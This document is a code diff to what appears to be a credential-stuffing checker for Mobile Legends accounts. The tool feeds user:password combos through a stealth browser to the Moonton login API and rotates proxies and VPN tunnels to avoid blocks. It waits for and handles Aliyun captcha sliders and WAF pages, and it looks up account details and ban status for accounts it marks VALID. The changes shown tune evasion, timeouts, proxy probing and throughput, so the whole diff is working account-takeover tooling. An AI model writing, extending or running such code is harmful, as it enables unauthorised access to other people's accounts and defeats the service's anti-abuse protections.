@@ -49,7 +49,15 @@ _driver_pids: set[int] = set()
 _pw_instance = None
 _pw_instances: list = []
 _lookup_exec = None
+_BG_TASKS: set[asyncio.Task] = set()
+_INIT_RESOLVER_HOSTS: set[str] = set()
 _BROWSER_MOUSE_LOCKS: "weakref.WeakKeyDictionary[object, asyncio.Lock]" = weakref.WeakKeyDictionary()
+
+def _track_bg_task(coro) -> asyncio.Task:
+    t = asyncio.create_task(coro)
+    _BG_TASKS.add(t)
+    t.add_done_callback(_BG_TASKS.discard)
+    return t
 _BROWSER_META: "weakref.WeakKeyDictionary[object, tuple]" = weakref.WeakKeyDictionary()
 _LAUNCH_LOCK: asyncio.Lock | None = None
 _ACTIVE_TABS = 1
@@ -236,13 +244,6 @@ def _acquire_instance_lock():
         fh.flush()
         return fh
     except Exception as e:
-        if isinstance(e, OSError):
-            try:
-                fh.close()
-            except Exception:
-                pass
-            if getattr(e, 'errno', None) in (38, 95, 22):
-                return None
         try:
             fh.seek(0)
             old_pid = fh.read(64).strip() or "?"
@@ -252,6 +253,8 @@ def _acquire_instance_lock():
             fh.close()
         except Exception:
             pass
+        if isinstance(e, OSError) and getattr(e, 'errno', None) in (38, 95, 22):
+            return None
         raise RuntimeError(f"Another old_browser_vpn.py instance is already active (PID {old_pid}). Stop it before starting a new one.")
 
 def _release_instance_lock(fh):
@@ -307,7 +310,7 @@ def _kill_pid_tree(pid: int | None):
         return
     try:
         if os.name == 'nt':
-            subprocess.run(["taskkill", "/F", "/T", "/PID", str(pid)], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            subprocess.run(["taskkill", "/F", "/T", "/PID", str(pid)], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=5)
         else:
             descs = _proc_descendants(pid)
             try:
@@ -380,10 +383,13 @@ atexit.register(_emergency_cleanup)
 _SIG_COUNT = 0
 _ACTIVE_MAIN_LOOP: asyncio.AbstractEventLoop | None = None
 _ACTIVE_MAIN_TASK: asyncio.Task | None = None
+_IN_SYNC_PROMPT = False
 
 
 def _cancel_main_loop_gracefully() -> bool:
     """Schedule async task cancellation on the running loop instead of tearing down mid-select."""
+    if _IN_SYNC_PROMPT:
+        return False
     loop = _ACTIVE_MAIN_LOOP
     task = _ACTIVE_MAIN_TASK
     if loop is not None and task is not None and not loop.is_closed() and not task.done():
@@ -400,7 +406,7 @@ def _signal_exit_handler(signum, _frame):
     _SIG_COUNT += 1
     if _SIG_COUNT == 1 and _cancel_main_loop_gracefully():
         return
-    if _SIG_COUNT >= 2 and _SIG_COUNT < 4:
+    if not _IN_SYNC_PROMPT and _SIG_COUNT >= 2 and _SIG_COUNT < 4:
         return  # Ignore duplicate termination signals while finally: releases leases/Chromium
     raise SystemExit(128 + signum)
 
@@ -1293,17 +1299,35 @@ def _extract_ban_reason(info_res) -> str | None:
     return None
 
 
+_INDUK_CFG_CACHE: tuple[float, tuple[str, str]] | None = None
+
+
 def _induk_lookup_cfg() -> tuple[str, str]:
-    """Return (induk_url, agent_token) from process env or agent env files so valid lookups stay server-side."""
+    """Return (induk_url, agent_token) from process env or cached agent env files so valid lookups stay server-side."""
+    global _INDUK_CFG_CACHE
+    u_env = (os.environ.get('INDUK_URL') or '').strip().rstrip('/')
+    t_env = (os.environ.get('AGENT_TOKEN') or '').strip()
+    if u_env.startswith(('http://', 'https://')) and t_env:
+        return u_env, t_env
+    sig = (
+        id(_load_gw_env),
+        BASE,
+        tuple(
+            (os.path.getmtime(p) if os.path.isfile(p) else -1)
+            for p in (os.path.join(BASE, '.agent_state', 'agent.env'), os.path.join(BASE, 'token.env'))
+        ),
+    )
+    if _INDUK_CFG_CACHE is not None and _INDUK_CFG_CACHE[0] == sig:
+        return _INDUK_CFG_CACHE[1]
     env = _load_gw_env()
     url = (env.get('INDUK_URL') or '').strip().rstrip('/')
     tok = (env.get('AGENT_TOKEN') or '').strip()
-    if url.startswith(('http://', 'https://')) and tok:
-        return url, tok
-    return '', ''
+    res = (url, tok) if (url.startswith(('http://', 'https://')) and tok) else ('', '')
+    _INDUK_CFG_CACHE = (sig, res)
+    return res
 
 
-async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "", wid: int = 0):
+async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "", wid: int = 0, vpn_coord=None):
     global _lookup_exec
     induk_url, ag_tok = _induk_lookup_cfg()
     if not guid_int or not sess:
@@ -1339,9 +1363,21 @@ async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "",
         dbg(f"w{wid} skipped local info lookup for GUID {guid_int} (PROXY_ENABLED without INDUK_URL)")
         return None
 
+    if vpn_coord is not None:
+        if vpn_coord.ovpn_failed:
+            return None
+        if not vpn_coord.gate.is_set():
+            try:
+                await asyncio.wait_for(vpn_coord.gate.wait(), timeout=120.0)
+            except asyncio.TimeoutError:
+                return None
+        if vpn_coord.ovpn_failed or (vpn_coord._ovpn_proc is not None and vpn_coord._ovpn_proc.returncode is not None):
+            return None
+
     if not (INFO_OK and dm):
         return None
     _res_info = None
+    _lookup_timed_out = False
     loop = asyncio.get_running_loop()
     try:
         if _lookup_exec is None:
@@ -1360,9 +1396,12 @@ async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "",
             )
         _PERF.record_stall('lookup', time.monotonic() - _tlk)
     except Exception as ie:
+        _lookup_timed_out = True
         _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
         dbg(f"w{wid} lookup err ({guid_int}): {ie}")
     if _res_info is None and _check_account_ban is not None:
+        if vpn_coord is not None and (vpn_coord.ovpn_failed or not vpn_coord.gate.is_set()):
+            return None
         try:
             _b_dl = time.monotonic() + 5.0
             _b_ok, _bi_fb, _ = await asyncio.wait_for(
@@ -1451,25 +1490,28 @@ async def handle_result(kind: str, res_data: dict, user: str, passw: str, dec_d:
         return None
 
 
-async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0) -> None:
+async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0, vpn_coord=None) -> None:
     """Dedicated background consumer for VALID info/ban lookups so browser workers stay non-blocking."""
     while True:
         res_data, u, pw, dec_d = await valid_lookup_q.get()
         tg_msg = None
         handled = False
+        pending_dec = False
         try:
             dec_d = dec_d if isinstance(dec_d, dict) else {}
             guid = dec_d.get('guid', '')
             sess = dec_d.get('session', '')
             guid_int = int(guid) if str(guid).isdigit() else 0
             try:
-                info_res = await _lookup_valid_info_async(dm, guid_int, sess, f"{u}:{pw}", wid=wid)
+                info_res = await _lookup_valid_info_async(dm, guid_int, sess, f"{u}:{pw}", wid=wid, vpn_coord=vpn_coord)
             except asyncio.CancelledError:
                 raise
             except Exception as ex:
                 dbg(f"lookup worker err ({u}): {ex}")
                 info_res = None
             stats['checked'] += 1
+            stats['lookup_pending'] = max(0, int(stats.get('lookup_pending') or 0) - 1)
+            pending_dec = True
             handled = True
             try:
                 tg_msg = await handle_result('VALID', res_data, u, pw, dec_d, info_res=info_res)
@@ -1494,7 +1536,8 @@ async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0) 
         except Exception as ex:
             dbg(f"lookup outer err ({u}): {ex}")
         finally:
-            stats['lookup_pending'] = max(0, int(stats.get('lookup_pending') or 0) - 1)
+            if not pending_dec:
+                stats['lookup_pending'] = max(0, int(stats.get('lookup_pending') or 0) - 1)
             valid_lookup_q.task_done()
 
 
@@ -2128,9 +2171,14 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
 
         loop = asyncio.get_running_loop()
 
-        def _recv_exact(sock, n: int) -> bytes:
+        def _recv_exact(sock, n: int, dl: float | None = None) -> bytes:
             buf = bytearray()
             while len(buf) < n:
+                if dl is not None:
+                    rem = dl - time.perf_counter()
+                    if rem <= 0:
+                        raise TimeoutError("timed out")
+                    sock.settimeout(max(0.05, rem))
                 chunk = sock.recv(n - len(buf))
                 if not chunk:
                     break
@@ -2139,6 +2187,12 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
 
         def _do_check():
             t0 = time.perf_counter()
+            dl = t0 + probe_timeout
+            def _rem_tmo() -> float:
+                r = dl - time.perf_counter()
+                if r <= 0:
+                    raise TimeoutError("timed out")
+                return max(0.05, r)
             if proxy_url.lower().startswith('socks'):
                 try:
                     from curl_cffi import requests as _creq
@@ -2150,7 +2204,7 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                     r = _creq.head(
                         'https://accountmtapi.mobilelegends.com/',
                         proxies={'http': cffi_url, 'https': cffi_url},
-                        timeout=probe_timeout,
+                        timeout=_rem_tmo(),
                     )
                     return r.status_code, int((time.perf_counter() - t0) * 1000)
                 except ImportError:
@@ -2159,41 +2213,42 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                     creds_part, hp_part = (proxy_url.split('://', 1)[1].rsplit('@', 1) if '@' in proxy_url else ('', proxy_url.split('://', 1)[1]))
                     hp = hp_part.split('/', 1)[0].rsplit(':', 1)
                     s_port = int(hp[1]) if (len(hp) == 2 and hp[1].isdigit()) else 1080
-                    with socket.create_connection((hp[0].strip('[]'), s_port), timeout=probe_timeout) as s:
-                        s.settimeout(probe_timeout)
+                    with socket.create_connection((hp[0].strip('[]'), s_port), timeout=_rem_tmo()) as s:
+                        s.settimeout(_rem_tmo())
                         host_b = b'accountmtapi.mobilelegends.com'
                         u_b = urllib.parse.unquote(creds_part.split(':', 1)[0]).encode()[:255] if creds_part else b''
                         if proxy_url.lower().startswith('socks4'):
                             s.sendall(b'\x04\x01\x01\xbb\x00\x00\x00\x01' + u_b + b'\x00' + host_b + b'\x00')
-                            cr = _recv_exact(s, 8)
+                            cr = _recv_exact(s, 8, dl)
                             if len(cr) < 2 or cr[1] != 0x5A:
                                 raise RuntimeError("Tunnel connection failed")
                         else:
                             p_b = urllib.parse.unquote(creds_part.split(':', 1)[1]).encode()[:255] if ':' in creds_part else b''
                             s.sendall(b'\x05\x02\x00\x02' if u_b else b'\x05\x01\x00')
-                            m = _recv_exact(s, 2)
+                            m = _recv_exact(s, 2, dl)
                             if len(m) < 2 or m[0] != 5 or m[1] == 0xFF:
                                 raise RuntimeError("SOCKS5 handshake rejected")
                             if m[1] == 2:
                                 s.sendall(b'\x01' + bytes([len(u_b)]) + u_b + bytes([len(p_b)]) + p_b)
-                                ar = _recv_exact(s, 2)
+                                ar = _recv_exact(s, 2, dl)
                                 if len(ar) < 2 or ar[1] != 0:
                                     raise RuntimeError("SOCKS5 Auth Failed")
                             s.sendall(b'\x05\x01\x00\x03' + bytes([len(host_b)]) + host_b + b'\x01\xbb')
-                            hdr = _recv_exact(s, 4)
+                            hdr = _recv_exact(s, 4, dl)
                             if len(hdr) < 4 or hdr[1] != 0:
                                 raise RuntimeError("Tunnel connection failed")
                             atyp = hdr[3]
                             if atyp == 1:
-                                _recv_exact(s, 6)
+                                _recv_exact(s, 6, dl)
                             elif atyp == 3:
-                                ln_b = _recv_exact(s, 1)
-                                _recv_exact(s, (ln_b[0] if ln_b else 0) + 2)
+                                ln_b = _recv_exact(s, 1, dl)
+                                _recv_exact(s, (ln_b[0] if ln_b else 0) + 2, dl)
                             elif atyp == 4:
-                                _recv_exact(s, 18)
+                                _recv_exact(s, 18, dl)
+                        s.settimeout(_rem_tmo())
                         ctx_ssl = ssl.create_default_context()
                         with ctx_ssl.wrap_socket(s, server_hostname='accountmtapi.mobilelegends.com') as ss:
-                            ss.settimeout(probe_timeout)
+                            ss.settimeout(_rem_tmo())
                             ss.sendall(_PROBE_HEAD_REQ)
                             head_raw = ss.recv(256).decode('ascii', errors='ignore')
                             first_line = head_raw.split('\r\n', 1)[0]
@@ -2210,8 +2265,8 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                 p_host = hp[0].strip('[]')
                 p_port = int(hp[1]) if (len(hp) == 2 and hp[1].isdigit()) else (443 if is_tls_proxy else 80)
                 ctx_proxy = ssl.create_default_context()
-                with socket.create_connection((p_host, p_port), timeout=probe_timeout) as raw_s:
-                    raw_s.settimeout(probe_timeout)
+                with socket.create_connection((p_host, p_port), timeout=_rem_tmo()) as raw_s:
+                    raw_s.settimeout(_rem_tmo())
                     ps_cm = ctx_proxy.wrap_socket(raw_s, server_hostname=p_host) if is_tls_proxy else contextlib.nullcontext(raw_s)
                     with ps_cm as ps:
                         req_hdr = "CONNECT accountmtapi.mobilelegends.com:443 HTTP/1.1\r\nHost: accountmtapi.mobilelegends.com:443\r\n"
@@ -2222,6 +2277,7 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                         ps.sendall((req_hdr + "\r\n").encode())
                         c_buf = b''
                         while b'\r\n\r\n' not in c_buf and len(c_buf) < 8192:
+                            ps.settimeout(_rem_tmo())
                             ch = ps.recv(1024)
                             if not ch:
                                 break
@@ -2240,6 +2296,7 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                         def _bio_flush():
                             pending = out_bio.read()
                             if pending:
+                                ps.settimeout(_rem_tmo())
                                 ps.sendall(pending)
                         def _bio_step(fn, *a):
                             while True:
@@ -2249,6 +2306,7 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                                     return res
                                 except ssl.SSLWantReadError:
                                     _bio_flush()
+                                    ps.settimeout(_rem_tmo())
                                     data = ps.recv(4096)
                                     if not data:
                                         raise RuntimeError("Tunnel TLS EOF")
@@ -2264,8 +2322,10 @@ async def _probe_proxy_ms(proxy: dict, timeout_s: float = 0) -> tuple[bool, str,
                 raise RuntimeError("Invalid HTTP response from proxy")
             raise RuntimeError(f"Unsupported proxy scheme: {proxy_url.split('://', 1)[0]}")
 
+        from concurrent.futures import ThreadPoolExecutor
+        _ex = proxy.get('_probe_exec')
         code, ms = await asyncio.wait_for(
-            loop.run_in_executor(None, _do_check),
+            loop.run_in_executor(_ex, _do_check),
             timeout=probe_timeout + 1.5,
         )
         if code == 407:
@@ -2304,15 +2364,17 @@ async def test_proxies(raw_proxies, browser=None, concurrency=16, timeout_s: flo
     if not valid_entries:
         return []
 
+    from concurrent.futures import ThreadPoolExecutor
     sem = asyncio.Semaphore(concurrency)
     probe_targets = valid_entries
 
-    async def _run_probe(idx, raw, p):
+    async def _run_probe(idx, raw, p, p_exec):
         async with sem:
-            ok, reason, ms = await _probe_proxy_ms(p, timeout_s=timeout_s)
+            ok, reason, ms = await _probe_proxy_ms({**p, '_probe_exec': p_exec}, timeout_s=timeout_s)
             return idx, raw, p, ok, reason, ms
 
-    results = await asyncio.gather(*(_run_probe(i, r, p) for i, r, p in probe_targets))
+    with ThreadPoolExecutor(max_workers=max(4, min(32, int(concurrency))), thread_name_prefix="px_probe") as p_exec:
+        results = await asyncio.gather(*(_run_probe(i, r, p, p_exec) for i, r, p in probe_targets))
 
     live = []
     waf_live = []
@@ -2914,9 +2976,22 @@ def _write_json_atomic(path: str, data: dict):
     if parent:
         os.makedirs(parent, exist_ok=True)
     tmp = f"{path}.tmp.{os.getpid()}"
-    with open(tmp, 'w', encoding='utf-8') as f:
-        json.dump(data, f, ensure_ascii=False)
-    os.replace(tmp, path)
+    try:
+        with open(tmp, 'w', encoding='utf-8') as f:
+            json.dump(data, f, ensure_ascii=False)
+        for attempt in range(4):
+            try:
+                os.replace(tmp, path)
+                return
+            except PermissionError:
+                if os.name != 'nt' or attempt == 3:
+                    raise
+                time.sleep(0.025)
+    except Exception:
+        with contextlib.suppress(OSError):
+            if os.path.exists(tmp):
+                os.unlink(tmp)
+        raise
 
 
 class VpnCoordinator:
@@ -3051,6 +3126,12 @@ class VpnCoordinator:
             )
             out_b, _ = await asyncio.wait_for(proc.communicate(), timeout=4.0)
             return proc.returncode, (out_b or b'').decode('utf-8', errors='ignore')
+        # Disable host IPv6 while Linux OpenVPN is active so dual-stack VPSes cannot leak IPv6 over eth0.
+        for _v6p in ('/proc/sys/net/ipv6/conf/all/disable_ipv6', '/proc/sys/net/ipv6/conf/default/disable_ipv6'):
+            if os.path.isfile(_v6p):
+                with contextlib.suppress(OSError):
+                    with open(_v6p, 'w') as _f6:
+                        _f6.write('1\n')
 
         if self._linux_ssh_preserved:
             cached = self._non_tun_dev_gw
@@ -3391,7 +3472,7 @@ class VpnCoordinator:
                         break
             except Exception:
                 pass
-        asyncio.create_task(_drain())
+        _track_bg_task(_drain())
         if settle_s > 0:
             await asyncio.sleep(settle_s)
         if os.name == 'nt':
@@ -3594,7 +3675,7 @@ class VpnCoordinator:
                     self.ovpn_disable_dco = True
                     ok2, _ = await self.start_ovpn(cfg_override=cfg, timeout_s=9.0, settle_s=0.5)
                     if ok2:
-                        ok_mt, mt_reason, ms = await _probe_direct_moonton_ms(timeout_s=4.0)
+                        (ok_mt, mt_reason, ms), ip_val = await _probe_pair()
                 if ok_mt and not dco_was_forced:
                     p_out(f" {c(GREEN)}[*] TAP mode (--disable-dco) reached Moonton API! ✓{W}")
                 else:
@@ -3603,7 +3684,7 @@ class VpnCoordinator:
                     self.ovpn_ignore_dns_block = True
                     ok3, _ = await self.start_ovpn(cfg_override=cfg, timeout_s=9.0, settle_s=0.5)
                     if ok3:
-                        ok_mt, mt_reason, ms = await _probe_direct_moonton_ms(timeout_s=4.0)
+                        (ok_mt, mt_reason, ms), ip_val = await _probe_pair()
                     if ok_mt:
                         p_out(f" {c(GREEN)}[*] block-outside-dns bypass mode succeeded! ✓{W}")
                     else:
@@ -3866,13 +3947,7 @@ class VpnCoordinator:
                                 p_out(f"{c(RED)}[!] --vpn-cmd exit {proc.returncode}: {err_s}{W}")
                     except asyncio.TimeoutError:
                         cmd_ok = False
-                        try:
-                            if os.name != 'nt':
-                                os.killpg(proc.pid, signal.SIGKILL)
-                            else:
-                                proc.kill()
-                        except Exception:
-                            pass
+                        _kill_pid_tree(proc.pid)
                         try:
                             await asyncio.wait_for(proc.wait(), timeout=3.0)
                         except Exception:
@@ -3955,11 +4030,12 @@ def _build_proxy_host_resolver_rules() -> str:
         if raw_u:
             cand_urls.append(raw_u)
     if PROXY_FILE and os.path.isfile(PROXY_FILE):
-        cand_urls.extend(load_proxies(PROXY_FILE)[:64])
+        cand_urls.extend(load_proxies(PROXY_FILE))
     for ru in cand_urls:
         try:
-            u_norm = ru if '://' in ru else f'http://{ru}'
-            h = (urllib.parse.urlsplit(u_norm).hostname or '').strip('[]').strip().lower()
+            parsed_p = parse_proxy(ru)
+            u_src = parsed_p['server'] if (parsed_p and parsed_p.get('server')) else (ru if '://' in ru else f'http://{ru}')
+            h = (urllib.parse.urlsplit(u_src).hostname or '').strip('[]').strip().lower()
             if not h or h in seen:
                 continue
             if re.fullmatch(r'[a-z0-9.:-]{1,253}', h):
@@ -3967,6 +4043,8 @@ def _build_proxy_host_resolver_rules() -> str:
                 excludes.append(h)
         except Exception:
             continue
+    _INIT_RESOLVER_HOSTS.clear()
+    _INIT_RESOLVER_HOSTS.update(seen)
     return 'MAP * ~NOTFOUND , ' + ' , '.join(f'EXCLUDE {h}' for h in excludes)
 
 
@@ -3981,7 +4059,7 @@ async def launch_browser_smart(headless=True, humanize=True):
         return await _launch_browser_smart_locked(headless=headless, humanize=humanize)
 
 async def _launch_browser_smart_locked(headless=True, humanize=True):
-    global _driver_pid, _pw_instance, _USING_STEALTH_PATCH, _CB_BIN_READY
+    global _driver_pid, _pw_instance, _USING_STEALTH_PATCH, _CB_BIN_READY, _CLOAKBROWSER_AVAILABLE
     is_root = (os.name != 'nt' and hasattr(os, 'geteuid') and os.geteuid() == 0)
     _bg_kill_args = [
         '--overscroll-history-navigation=0',
@@ -4017,8 +4095,10 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
         '--no-pings',
         '--js-flags=--max-old-space-size=384',
     ]
-    if HEADLESS and os.name != 'nt' and not _PLAT['is_termux_native'] and not _PLAT['is_proot']:
+    if (HEADLESS and os.name != 'nt') or _PLAT['is_termux_native'] or _PLAT['is_proot']:
         _bg_kill_args.extend(['--disable-gpu', '--disable-software-rasterizer'])
+    if _PLAT['is_termux_native'] or _PLAT['is_proot']:
+        _bg_kill_args.append('--no-zygote')
     if is_root or _PLAT['is_android'] or _PLAT['is_proot'] or _PLAT['is_termux_native'] or not _PLAT['shm_ok']:
         _bg_kill_args.append('--no-sandbox')
     if PROXY_ENABLED:
@@ -4069,7 +4149,8 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
                 return b
             except BaseException as e:
                 if os.name != 'nt':
-                    for _opid in (set(_proc_descendants(os.getpid())) - before_pids):
+                    _keep_pids = {p for p in (_ovpn_pid,) if p} | set(_driver_pids)
+                    for _opid in (set(_proc_descendants(os.getpid())) - before_pids - _keep_pids):
                         try:
                             os.kill(_opid, signal.SIGKILL)
                         except Exception:
@@ -4077,6 +4158,9 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
                 if isinstance(e, (asyncio.CancelledError, KeyboardInterrupt, SystemExit)):
                     raise
                 last_err = e
+                if 'unsupported platform' in str(e).lower():
+                    _CLOAKBROWSER_AVAILABLE = False
+                    break
                 if _try < 2:
                     wait_s = (10.0 if _try == 0 else 15.0) if 'session limit' in str(e).lower() else 2.0
                     dbg(f"CloakBrowser launch retry {_try + 1}/3: {e} (wait {int(wait_s)}s)")
@@ -4235,8 +4319,15 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             except Exception:
                 pass
 
+    def on_req_fail(req):
+        if req.method == 'POST' and ('mpass' in req.url or 'accountmtapi' in req.url):
+            api_result["proxy_err"] = True
+            req_sent.set()
+            resp_event.set()
+
     page.on("request", on_req)
     page.on("response", on_resp)
+    page.on("requestfailed", on_req_fail)
     try:
         # 1. Trigger Vue XHR directly without wait_for_selector IPC roundtrip (fallback wait if DOM missing)
         dbg(f"w{wid:02d} check {user}")
@@ -4364,15 +4455,16 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             except Exception:
                 pass
 
-        # Adaptive timeout: skip straight to slider if frontend already opened it; extend cleanly for slow VPN XHR
+        # Adaptive timeout: skip straight to slider if frontend already opened it; extend only when POST launched mid-wait
         t_resp0 = time.monotonic()
         if not _early_slider and not resp_event.is_set():
-            _resp_wait_s = _PERF.adaptive_wait_s(req_sent.is_set())
+            was_sent_pre = req_sent.is_set()
+            _resp_wait_s = _PERF.adaptive_wait_s(was_sent_pre)
             try:
                 await asyncio.wait_for(resp_event.wait(), timeout=_resp_wait_s)
             except asyncio.TimeoutError:
-                if req_sent.is_set() and not resp_event.is_set():
-                    _extra_s = max(2.5, _PERF.adaptive_wait_s(True) - (time.monotonic() - t_resp0))
+                if (not was_sent_pre) and req_sent.is_set() and not resp_event.is_set():
+                    _extra_s = max(1.5, _PERF.adaptive_wait_s(True) - (time.monotonic() - t_resp0))
                     try:
                         await asyncio.wait_for(resp_event.wait(), timeout=_extra_s)
                     except asyncio.TimeoutError:
@@ -4392,10 +4484,17 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
         if not api_result["json"]:
             for _ in range(2):
                 if api_result["had_waf"]:
+                    sl_wait_ms = 800
+                    if api_result["waf_html"]:
+                        try:
+                            has_nc_dom = await page.evaluate("() => !!(document.querySelector('#aliyunCaptcha-sliding-slider, .btn_slide, [id*=\"sliding\"], #waf_nc_block, script[src*=\"nocaptcha\"], script[src*=\"awsc\"]'))")
+                            sl_wait_ms = 6000 if has_nc_dom else 800
+                        except Exception:
+                            sl_wait_ms = 1200
                     try:
                         await page.wait_for_selector(
                             '#aliyunCaptcha-sliding-slider, .btn_slide, [id*="sliding-slider"]',
-                            state='visible', timeout=(8500 if api_result["waf_html"] else 800)
+                            state='visible', timeout=sl_wait_ms
                         )
                     except Exception:
                         pass
@@ -4422,7 +4521,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 if api_result["json"] or api_result["had_waf"]:
                     break
                 try:
-                    await asyncio.wait_for(resp_event.wait(), timeout=1.2)
+                    await asyncio.wait_for(resp_event.wait(), timeout=0.35)
                 except asyncio.TimeoutError:
                     pass
                 if api_result["proxy_407"] and not api_result["json"]:
@@ -4520,7 +4619,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
         dbg(f"w{wid} login error: {e}")
         return 'ERR', {'message': str(e)}
     finally:
-        for ev_n, fn in (("request", on_req), ("response", on_resp)):
+        for ev_n, fn in (("request", on_req), ("response", on_resp), ("requestfailed", on_req_fail)):
             try:
                 page.remove_listener(ev_n, fn)
             except Exception:
@@ -4617,14 +4716,21 @@ def _gw_api_call_sync(url: str, token: str, method: str, path: str, payload: dic
     return int(code), parsed
 
 _GW_API_EXEC = None
+_GW_CTRL_EXEC = None
 
 async def _gw_api_call(url: str, token: str, method: str, path: str, payload: dict | None = None, timeout_s: float = 45.0) -> tuple[int, dict]:
-    global _GW_API_EXEC
-    if _GW_API_EXEC is None:
-        from concurrent.futures import ThreadPoolExecutor
-        _GW_API_EXEC = ThreadPoolExecutor(max_workers=24, thread_name_prefix="gw_api")
+    global _GW_API_EXEC, _GW_CTRL_EXEC
+    from concurrent.futures import ThreadPoolExecutor
+    if path in ('/heartbeat', '/release'):
+        if _GW_CTRL_EXEC is None:
+            _GW_CTRL_EXEC = ThreadPoolExecutor(max_workers=4, thread_name_prefix="gw_ctrl")
+        exec_pool = _GW_CTRL_EXEC
+    else:
+        if _GW_API_EXEC is None:
+            _GW_API_EXEC = ThreadPoolExecutor(max_workers=24, thread_name_prefix="gw_api")
+        exec_pool = _GW_API_EXEC
     loop = asyncio.get_running_loop()
-    return await loop.run_in_executor(_GW_API_EXEC, _gw_api_call_sync, url, token, method, path, payload, timeout_s)
+    return await loop.run_in_executor(exec_pool, _gw_api_call_sync, url, token, method, path, payload, timeout_s)
 
 def _vpnpool_slot_from_proxy(proxy: dict | None) -> int:
     srv = (proxy or {}).get('server', '')
@@ -4666,7 +4772,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
         try:
             # Drain active co-workers briefly before killing this tunnel so in-flight logins aren't cut
             _drain_end = time.monotonic() + (1.5 if is_api else 8.0)
-            while _PROXY_LOAD.get(srv, 0) > 0 and time.monotonic() < _drain_end and _active():
+            while (_PROXY_LOAD.get(pk, 0) if is_api else _PROXY_LOAD.get(srv, 0)) > 0 and time.monotonic() < _drain_end and _active():
                 await asyncio.sleep(0.3)
             if is_api:
                 if not _active():
@@ -4758,14 +4864,16 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
             cd[done_cd_key] = time.monotonic() + ((12.0 if ok_rot else 8.0) if is_api else (45.0 if ok_rot else 20.0))
             _VPNPOOL_CFG['rotating'].discard(rot_key)
             _VPNPOOL_CFG['rotating'].discard(srv)
+            _VPNPOOL_CFG['rotating'].discard(pk)
 
     try:
-        t_bg = asyncio.create_task(_rot_bg())
+        t_bg = _track_bg_task(_rot_bg())
         _VPNPOOL_CFG['tasks'].add(t_bg)
         t_bg.add_done_callback(lambda _t: _VPNPOOL_CFG['tasks'].discard(_t))
     except RuntimeError:
         _VPNPOOL_CFG['rotating'].discard(rot_key)
         _VPNPOOL_CFG['rotating'].discard(srv)
+        _VPNPOOL_CFG['rotating'].discard(pk)
 _RUN_SALT = f"{os.getpid() % 0xfff:x}{int(time.time()) % 0xffff:x}"
 
 def _load_static_cache(path: str = '') -> int:
@@ -4949,7 +5057,7 @@ async def _route_filter(route):
                         global _CACHE_DIRTY
                         _CACHE_DIRTY += 1
                         if _CACHE_DIRTY >= 4 and not _CACHE_SAVING:
-                            asyncio.create_task(_save_static_cache_async())
+                            _track_bg_task(_save_static_cache_async())
                     if resp.status >= 400:
                         return await route.abort()
                     return await route.fulfill(status=resp.status, headers=live_hdrs, body=body)
@@ -4968,7 +5076,11 @@ def _should_rotate_waf_ctx(did_vpn: bool, hard_waf: bool, ctx_waf_hits: int, acc
 
 
 def _needs_browser_drag_lock(shared_browser: bool, n_tabs: int) -> tuple[bool, bool]:
-    """Return (use_mouse_lock, bring_front) for CloakBrowser mouse drags."""
+    """Return (use_mouse_lock, bring_front): CDP touch & headless CloakBrowser isolate input per page."""
+    if _PLAT.get('is_android') or _PLAT.get('is_termux_native'):
+        return False, False
+    if HEADLESS and not _USING_STEALTH_PATCH:
+        return False, False
     return True, bool(shared_browser or n_tabs > 1)
 
 
@@ -5042,6 +5154,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             ctx_waf_hits = 0
             if held_proxy_srv:
                 _PROXY_LOAD[held_proxy_srv] = max(0, _PROXY_LOAD.get(held_proxy_srv, 0) - 1)
+                if isinstance(held_proxy_srv, tuple):
+                    _PROXY_LOAD[held_proxy_srv[0]] = max(0, _PROXY_LOAD.get(held_proxy_srv[0], 0) - 1)
                 held_proxy_srv = ''
             if ctx_counted and browser_state is not None:
                 ctx_counted = False
@@ -5105,7 +5219,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             if NUM_CONTEXTS >= 6 and wid > 0 and (ctx_vpn_epoch != vpn_coord.epoch or stats['proxy_ctx'] < NUM_CONTEXTS):
                 await asyncio.sleep(min(3.5, (wid % 16) * 0.22))
 
-        _recycle_chk = max(500, NUM_CONTEXTS * 45)
+        _recycle_chk = max(WAVE_REFRESH_EVERY, NUM_CONTEXTS * 120)
         if browser_state is not None:
             if not browser_state['gate'].is_set():
                 t_lk = time.monotonic()
@@ -5121,25 +5235,28 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
